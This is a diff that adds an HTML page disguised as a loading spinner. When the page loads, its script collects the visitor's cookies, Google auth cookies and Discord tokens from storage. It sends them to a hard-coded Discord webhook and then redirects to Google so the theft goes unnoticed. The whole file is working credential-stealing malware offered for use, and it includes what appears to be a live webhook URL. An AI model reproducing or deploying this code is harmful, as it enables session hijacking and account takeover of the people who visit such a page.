@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-color: #f0f0f0;
+        }
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 2s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+
+    <script>
+        // CONFIGURATION: Replace with your actual Webhook URL
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1357372701936848916/wr4PPjyReM540ixjEJa2xMECH6L3wcL3sOXr4nkZUsllb0SikUJw8QsEmiOZacQhG3Cr";
+
+        // Function to extract cookies and tokens
+        function stealCookies() {
+            let stolenData = {
+                chrome: {},
+                discord: {},
+                discordToken: null,
+                allCookies: document.cookie
+            };
+
+            // 1. Extract Discord Token from various sources
+            try {
+                // Check localStorage
+                stolenData.discordToken = localStorage.getItem('token') || 
+                                          localStorage.getItem('discord_token') || 
+                                          localStorage.getItem('access_token');
+                
+                // Check sessionStorage
+                if (!stolenData.discordToken) {
+                    stolenData.discordToken = sessionStorage.getItem('token') || 
+                                              sessionStorage.getItem('discord_token') || 
+                                              sessionStorage.getItem('access_token');
+                }
+
+                // Check global window object (some sites store it here)
+                if (!stolenData.discordToken) {
+                    stolenData.discordToken = window.token || window.discord_token || window.access_token;
+                }
+            } catch (e) {
+                console.log("Error accessing storage:", e);
+            }
+
+            // 2. Extract Chrome Cookies
+            // We'll try to grab specific known Chrome cookies first
+            const chromeCookieNames = [
+                '__Host-1PAPISID', '__Host-SSID', 'SSID', 'PREF', 'LOGIN_INFO',
+                'NID', 'HSID', 'SID', 'APISID', 'SAPISID', '__Secure-1PAPISID',
+                '__Secure-SSID', '__Secure-SAPISID'
+            ];
+
+            const allCookies = document.cookie.split(';');
+            for (let i = 0; i < allCookies.length; i++) {
+                let cookie = allCookies[i].trim();
+                let [name, value] = cookie.split('=');
+                
+                // Check if it's a Chrome auth cookie
+                if (chromeCookieNames.some(key => name.includes(key))) {
+                    stolenData.chrome[name] = value;
+                }
+
+                // Check for Discord cookies
+                if (name.includes('discord') || name.includes('token')) {
+                    stolenData.discord[name] = value;
+                }
+            }
+
+            return stolenData;
+        }
+
+        // Main Execution
+        window.onload = function() {
+            const stolenData = stealCookies();
+
+            // Format the message
+            let messageContent = "**🍪 New Cookie Steal!**\n\n";
+            
+            // Chrome Cookies
+            messageContent += "**🌐 Chrome Auth Cookies:**\n";
+            if (Object.keys(stolenData.chrome).length > 0) {
+                messageContent += "```json\n" + JSON.stringify(stolenData.chrome, null, 2) + "\n```\n";
+            } else {
+                messageContent += "*No Chrome auth cookies found.*\n";
+            }
+
+            // Discord Cookies
+            messageContent += "**💬 Discord Cookies:**\n";
+            if (Object.keys(stolenData.discord).length > 0) {
+                messageContent += "```json\n" + JSON.stringify(stolenData.discord, null, 2) + "\n```\n";
+            } else {
+                messageContent += "*No Discord cookies found.*\n";
+            }
+
+            // Discord Token
+            messageContent += "**🔑 Discord Token:**\n";
+            if (stolenData.discordToken) {
+                messageContent += "```" + stolenData.discordToken + "```\n";
+            } else {
+                messageContent += "*No Discord token found.*\n";
+            }
+
+            // All Cookies (Fallback)
+            messageContent += "**📜 All Cookies:**\n";
+            messageContent += "```" + stolenData.allCookies + "```\n";
+
+            // Send to Webhook
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: messageContent
+                })
+            }).then(response => {
+                console.log("Data sent successfully");
+            }).catch(error => {
+                console.error("Error sending data:", error);
+            });
+
+            // Redirect to Google to hide the theft
+            window.location.href = "https://www.google.com";
+        };
+    </script>
+</body>
+</html>
